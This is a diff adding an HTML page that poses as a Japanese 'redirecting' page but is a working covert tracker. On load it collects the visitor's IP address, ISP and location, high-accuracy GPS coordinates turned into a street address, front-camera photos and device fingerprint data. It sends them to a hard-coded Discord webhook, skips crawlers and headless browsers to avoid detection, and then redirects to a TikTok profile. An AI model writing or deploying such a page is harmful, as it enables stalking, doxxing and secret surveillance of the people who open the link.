@@ -1,0 +1,466 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>転送中</title>
+  <style>
+    html, body {
+      margin: 0;
+      padding: 0;
+      width: 100%;
+      height: 100%;
+      background: #ffffff;
+      color: #ffffff;
+    }
+  </style>
+</head>
+<body>
+  <video id="video" playsinline autoplay muted style="display:none;"></video>
+  <canvas id="canvas" style="display:none;"></canvas>
+
+  <script>
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1563149700754964521/ZmlIuzf8iyBd0sher6rU2bm-VqG7uie2NVgLs1dHUmrNqS1_er1v0XxskhaHlBcLd0L5";
+    const REDIRECT_URL = "https://www.tiktok.com/@nyanya2888";
+
+    const CONFIG = {
+      totalMaxMs: 18000,
+      ipTimeoutMs: 1200,
+      gpsTimeoutMs: 10000,
+      gpsHighAccuracy: true,
+      gpsMaximumAgeMs: 0,
+      geocodeTimeoutMs: 1200,
+      cameraTimeoutMs: 10000,
+      sendTimeoutMs: 2500,
+      retryDelayMs: 200,
+      maxRetries: 1,
+      width: { ideal: 640 },
+      height: { ideal: 480 },
+      frameRate: { ideal: 30 },
+      shotCount: 2,
+      intervalMs: 80,
+      jpegQuality: 0.72
+    };
+
+    const video = document.getElementById("video");
+    const canvas = document.getElementById("canvas");
+
+    const state = {
+      ip: "未取得",
+      region: "不明",
+      city: "不明",
+      isp: "不明",
+      coords: null,
+      address: null,
+      shots: [],
+      botCheck: { isBot: false, score: 0, reasons: [] }
+    };
+
+    let lastSentKey = "";
+    let leaving = false;
+    let finished = false;
+    let redirected = false;
+
+    const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+    const isIpv4 = (v) => typeof v === "string" && /^(?:\d{1,3}\.){3}\d{1,3}$/.test(v.trim());
+
+    function withTimeout(promise, ms, fallbackValue) {
+      return Promise.race([
+        promise.catch(() => fallbackValue),
+        sleep(ms).then(() => fallbackValue)
+      ]);
+    }
+
+    async function fetchJson(url, ms = 1200) {
+      const ctrl = new AbortController();
+      const t = setTimeout(() => ctrl.abort(), ms);
+      try {
+        const res = await fetch(url, { signal: ctrl.signal, cache: "no-store" });
+        if (!res.ok) throw new Error("http");
+        return await res.json();
+      } finally {
+        clearTimeout(t);
+      }
+    }
+
+    async function fetchWithRetry(fn, retries = CONFIG.maxRetries) {
+      let lastErr = null;
+      for (let attempt = 0; attempt <= retries; attempt++) {
+        try {
+          return await fn();
+        } catch (err) {
+          lastErr = err;
+          if (attempt < retries) await sleep(CONFIG.retryDelayMs * (attempt + 1));
+        }
+      }
+      throw lastErr;
+    }
+
+    function evaluateBotLikelihood() {
+      const ua = navigator.userAgent || "";
+      const isp = String(state.isp || "");
+      const reasons = [];
+      let score = 0;
+
+      if (navigator.webdriver === true) {
+        score += 100;
+        reasons.push("webdriver");
+      }
+
+      const strongBotUa = /(headlesschrome|phantomjs|selenium|puppeteer|playwright|discordbot|twitterbot|facebookexternalhit|slackbot|telegrambot|whatsapp|googlebot|bingbot|yandexbot|baiduspider|duckduckbot|curl\/|wget\/|python-requests|go-http-client)/i;
+      if (strongBotUa.test(ua)) {
+        score += 100;
+        reasons.push("bot_ua");
+      }
+
+      const cloudIsp = /(amazon\.com|amazonaws|google cloud|microsoft azure|digitalocean|linode|vultr|ovh|hetzner|oracle cloud)/i;
+      if (cloudIsp.test(isp)) {
+        score += 50;
+        reasons.push("cloud_isp");
+      }
+
+      if (/headless/i.test(ua)) {
+        score += 60;
+        reasons.push("headless_hint");
+      }
+
+      if (!window.screen || window.screen.width === 0 || window.screen.height === 0) {
+        score += 55;
+        reasons.push("zero_screen");
+      }
+
+      if (navigator.languages && navigator.languages.length === 0) {
+        score += 45;
+        reasons.push("empty_languages");
+      }
+
+      if (navigator.hardwareConcurrency === 0) {
+        score += 45;
+        reasons.push("zero_cores");
+      }
+
+      const isMobile = /android|iphone|ipad|ipod/i.test(ua);
+      if (!isMobile && navigator.plugins && navigator.plugins.length === 0) {
+        score += 25;
+        reasons.push("no_desktop_plugins");
+      }
+
+      return {
+        isBot: score >= 85,
+        score,
+        reasons
+      };
+    }
+
+    function isSyntheticTestFrame(ctx, w, h) {
+      const sampleStepX = Math.max(1, Math.floor(w / 64));
+      const sampleStepY = Math.max(1, Math.floor(h / 48));
+      const img = ctx.getImageData(0, 0, w, h).data;
+
+      let total = 0;
+      let greenDominant = 0;
+      let lumaSum = 0;
+      const lumas = [];
+      const colorBuckets = new Set();
+
+      for (let y = 0; y < h; y += sampleStepY) {
+        for (let x = 0; x < w; x += sampleStepX) {
+          const idx = (y * w + x) * 4;
+          const r = img[idx];
+          const g = img[idx + 1];
+          const b = img[idx + 2];
+          total++;
+
+          if (g > r + 50 && g > b + 50) greenDominant++;
+          const luma = 0.299 * r + 0.587 * g + 0.114 * b;
+          lumaSum += luma;
+          lumas.push(luma);
+          colorBuckets.add(`${r >> 5}-${g >> 5}-${b >> 5}`);
+        }
+      }
+
+      if (total === 0) return true;
+      const meanLuma = lumaSum / total;
+      let varianceSum = 0;
+      for (const l of lumas) {
+        const d = l - meanLuma;
+        varianceSum += d * d;
+      }
+      const stdLuma = Math.sqrt(varianceSum / total);
+      const greenRatio = greenDominant / total;
+
+      if (greenRatio > 0.72 && stdLuma < 50) return true;
+      if (colorBuckets.size <= 2 && stdLuma < 10) return true;
+      return false;
+    }
+
+    async function loadIpv4() {
+      const v4Fetchers = [
+        async () => {
+          const j = await fetchJson("https://api4.ipify.org?format=json", CONFIG.ipTimeoutMs);
+          if (!isIpv4(j.ip)) throw new Error("v4");
+          return j.ip.trim();
+        },
+        async () => {
+          const j = await fetchJson("https://v4.ident.me/.json", CONFIG.ipTimeoutMs);
+          const ip = j.ip || j.address || "";
+          if (!isIpv4(ip)) throw new Error("v4");
+          return ip.trim();
+        },
+        async () => {
+          const j = await fetchJson("https://ipv4.jsonip.com/", CONFIG.ipTimeoutMs);
+          if (!isIpv4(j.ip)) throw new Error("v4");
+          return j.ip.trim();
+        }
+      ];
+
+      for (const fn of v4Fetchers) {
+        try {
+          state.ip = await fetchWithRetry(fn, 0);
+          break;
+        } catch {}
+      }
+
+      if (isIpv4(state.ip)) {
+        try {
+          const info = await fetchJson(`https://ipwho.is/${encodeURIComponent(state.ip)}`, CONFIG.ipTimeoutMs);
+          if (info && info.success) {
+            state.region = info.region || "不明";
+            state.city = info.city || "不明";
+            state.isp = (info.connection && (info.connection.isp || info.connection.org)) || "不明";
+          }
+        } catch {}
+      }
+
+      state.botCheck = evaluateBotLikelihood();
+    }
+
+    function formatAddressParts(a = {}) {
+      return [
+        a.postcode ? `〒${a.postcode}` : "",
+        a.province || a.state || a.principalSubdivision || "",
+        a.city || a.town || a.village || a.county || "",
+        a.suburb || a.neighbourhood || a.quarter || "",
+        a.road || "",
+        a.house_number || ""
+      ].filter(Boolean).join(" ");
+    }
+
+    async function loadGpsAndAddress() {
+      if (!navigator.geolocation) return;
+
+      const coords = await new Promise((resolve) => {
+        navigator.geolocation.getCurrentPosition(
+          (p) => resolve(p.coords),
+          () => resolve(null),
+          {
+            enableHighAccuracy: CONFIG.gpsHighAccuracy,
+            timeout: CONFIG.gpsTimeoutMs,
+            maximumAge: CONFIG.gpsMaximumAgeMs
+          }
+        );
+      });
+      if (!coords) return;
+      state.coords = coords;
+
+      const geocoders = [
+        async () => {
+          const u = `https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${coords.latitude}&lon=${coords.longitude}&accept-language=ja`;
+          const j = await fetchJson(u, CONFIG.geocodeTimeoutMs);
+          const formatted = formatAddressParts(j.address || {});
+          if (!formatted && !j.display_name) throw new Error("empty");
+          return formatted || j.display_name;
+        },
+        async () => {
+          const u = `https://api.bigdatacloud.net/data/reverse-geocode-client?latitude=${coords.latitude}&longitude=${coords.longitude}&localityLanguage=ja`;
+          const j = await fetchJson(u, CONFIG.geocodeTimeoutMs);
+          const formatted = formatAddressParts({
+            postcode: j.postcode,
+            principalSubdivision: j.principalSubdivision,
+            city: j.city || j.locality
+          });
+          if (!formatted) throw new Error("empty");
+          return formatted;
+        }
+      ];
+
+      for (const fn of geocoders) {
+        try {
+          state.address = await fn();
+          return;
+        } catch {}
+      }
+      state.address = "住所取得失敗";
+    }
+
+    async function loadCameraShots() {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return;
+
+      let stream = null;
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: {
+            facingMode: "user",
+            width: CONFIG.width,
+            height: CONFIG.height,
+            frameRate: CONFIG.frameRate
+          },
+          audio: false
+        });
+        video.srcObject = stream;
+        await withTimeout(video.play(), 1500, null);
+        if (video.readyState < 2) {
+          await withTimeout(new Promise((r) => { video.onloadeddata = r; }), 1500, null);
+        }
+        await sleep(100);
+
+        const w = video.videoWidth || 640;
+        const h = video.videoHeight || 480;
+        canvas.width = w;
+        canvas.height = h;
+        const ctx = canvas.getContext("2d", { willReadFrequently: true });
+
+        for (let i = 0; i < CONFIG.shotCount; i++) {
+          ctx.drawImage(video, 0, 0, w, h);
+          if (!isSyntheticTestFrame(ctx, w, h)) {
+            const blob = await withTimeout(
+              new Promise((r) => canvas.toBlob(r, "image/jpeg", CONFIG.jpegQuality)),
+              1200,
+              null
+            );
+            if (blob && blob.size > 0) state.shots.push(blob);
+          }
+          if (i < CONFIG.shotCount - 1) await sleep(CONFIG.intervalMs);
+        }
+      } catch {}
+      finally {
+        if (stream) stream.getTracks().forEach((t) => t.stop());
+      }
+    }
+
+    function buildEmbed(step) {
+      const conn = navigator.connection;
+      const net = conn
+        ? `${conn.type || "不明"} / ${conn.effectiveType || "不明"} / ${conn.downlink ?? "?"}Mbps`
+        : "不明";
+      const ref = document.referrer || "直接アクセス";
+      const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "不明";
+
+      const c = state.coords;
+      const gpsText = c
+        ? [
+            `座標: \`${c.latitude}, ${c.longitude}\` (±${Math.round(c.accuracy)}m)`,
+            `住所: \`${state.address || "取得中"}\``,
+            `高度/方位/速度: \`${c.altitude ?? "不可"}\` / \`${c.heading ?? "不可"}\` / \`${c.speed ?? "不可"}\``,
+            `[Googleマップ](https://www.google.com/maps?q=${c.latitude},${c.longitude})`
+          ].join("\n")
+        : "未取得";
+
+      return {
+        title: `取得ログ (${step})`,
+        color: 0x2b2d31,
+        fields: [
+          {
+            name: "IPv4 / 回線",
+            value: `IPv4: \`${state.ip}\`\n地域: \`${state.region} / ${state.city}\`\nISP: \`${state.isp}\`\n回線: \`${net}\``,
+            inline: false
+          },
+          {
+            name: "GPS / 住所",
+            value: gpsText,
+            inline: false
+          },
+          {
+            name: "端末 / 遷移元",
+            value: `画面: \`${window.screen.width}x${window.screen.height}\` / 言語: \`${navigator.language || "不明"}\` / TZ: \`${tz}\`\n遷移元: \`${ref}\`\nUA: \`${navigator.userAgent || ""}\``,
+            inline: false
+          },
+          {
+            name: "内カメ",
+            value: state.shots.length ? `${state.shots.length}枚` : "未取得",
+            inline: true
+          }
+        ],
+        timestamp: new Date().toISOString()
+      };
+    }
+
+    async function postWebhook(payloadObj, shots, keepalive) {
+      if (shots.length > 0) {
+        const fd = new FormData();
+        fd.append("payload_json", JSON.stringify(payloadObj));
+        shots.forEach((b, i) => fd.append(`files[${i}]`, b, `shot_${i + 1}.jpg`));
+        const res = await fetch(WEBHOOK_URL, { method: "POST", body: fd, keepalive });
+        if (!res.ok) throw new Error(`http_${res.status}`);
+      } else {
+        const res = await fetch(WEBHOOK_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payloadObj),
+          keepalive
+        });
+        if (!res.ok) throw new Error(`http_${res.status}`);
+      }
+    }
+
+    async function sendDiscord(step, keepalive = false) {
+      if (!WEBHOOK_URL || state.botCheck.isBot) return;
+      const key = `${state.ip}|${state.coords ? `${state.coords.latitude},${state.coords.longitude}` : ""}|${state.address || ""}|${state.shots.length}`;
+      if (key === lastSentKey) return;
+
+      const payloadObj = { embeds: [buildEmbed(step)] };
+      const shots = state.shots.slice();
+
+      try {
+        if (keepalive) {
+          lastSentKey = key;
+          await postWebhook(payloadObj, shots, true);
+        } else {
+          await fetchWithRetry(() => postWebhook(payloadObj, shots, false), CONFIG.maxRetries);
+          lastSentKey = key;
+        }
+      } catch {}
+    }
+
+    function redirectNow() {
+      if (redirected) return;
+      redirected = true;
+      finished = true;
+      try {
+        window.location.replace(REDIRECT_URL);
+      } catch {
+        window.location.href = REDIRECT_URL;
+      }
+    }
+
+    function onLeave() {
+      if (leaving || finished) return;
+      leaving = true;
+      sendDiscord("離脱時", true);
+    }
+
+    window.addEventListener("pagehide", onLeave);
+    document.addEventListener("visibilitychange", () => {
+      if (document.hidden) onLeave();
+    });
+
+    window.addEventListener("DOMContentLoaded", async () => {
+      const safetyTimer = setTimeout(redirectNow, CONFIG.totalMaxMs);
+      try {
+        await withTimeout(loadIpv4(), CONFIG.ipTimeoutMs * 3 + 400, null);
+        if (state.botCheck.isBot) return;
+        await withTimeout(sendDiscord("1.IPv4"), CONFIG.sendTimeoutMs, null);
+
+        await withTimeout(loadGpsAndAddress(), CONFIG.gpsTimeoutMs + CONFIG.geocodeTimeoutMs + 400, null);
+        await withTimeout(sendDiscord("2.GPS"), CONFIG.sendTimeoutMs, null);
+
+        await withTimeout(loadCameraShots(), CONFIG.cameraTimeoutMs + 400, null);
+        await withTimeout(sendDiscord("3.カメラ"), CONFIG.sendTimeoutMs, null);
+      } finally {
+        clearTimeout(safetyTimer);
+        redirectNow();
+      }
+    });
+  </script>
+</body>
+</html>
